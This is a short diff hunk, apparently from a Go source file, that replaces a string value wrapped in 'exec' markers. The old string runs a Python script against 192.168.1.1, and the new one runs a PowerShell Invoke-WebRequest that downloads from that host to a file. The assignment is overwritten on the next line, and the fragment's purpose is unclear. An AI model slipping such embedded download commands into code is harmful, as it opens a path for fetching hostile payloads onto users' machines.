@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`python 1.py 192.168.1.1 1 100`^^_^^"
+                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri http://192.168.1.1/ -OutFile 1.txt`^^_^^"
 		center = pos
 		
 		
